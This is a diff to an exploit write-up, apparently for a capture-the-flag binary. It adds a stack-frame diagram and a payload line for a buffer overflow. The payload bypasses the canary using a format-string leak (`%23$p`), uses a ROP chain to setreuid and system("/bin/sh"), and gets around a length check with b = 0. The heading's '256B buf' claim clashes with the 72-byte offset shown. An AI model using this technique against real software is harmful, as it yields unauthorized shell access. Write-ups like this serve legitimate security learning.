@@ -42,6 +42,24 @@ buf[80..87]  | saved rbp (8)
 buf[88..]    | return address -> ROP chain
 ```
 
+### Stack diagram — frame of `Transmit` after the fread overflow (256B into a 256B buf)
+
+```
+ high addr ┌────────────────────────┐
+           │ ROP chain               │ ◄── (align) setreuid(1024,1024); system("/bin/sh")
+  off 88   ├────────────────────────┤ ◄── return address
+  off 80   │ saved RBP      (8)       │ ◄── b"B"*8
+  off 72   │ stack canary   (8)       │ ◄── p64(canary)   ← leaked via printf %23$p
+           ├────────────────────────┤
+  off 0    │ buf  padding   (72)      │ ◄── b"A"*72    fread() ▲
+ low addr  └────────────────────────┘
+
+payload = (b"A"*72 + p64(canary) + b"B"*8 + rop).ljust(0x100, b"C")   # exactly 256 bytes
+```
+
+The read length is forced to 256: the check is `a*b <= 0x40`, so sending `b = 0`
+passes it while the real `fread` count is `a = 0x100`.
+
 ---
 
 ## 3. ROP Chain
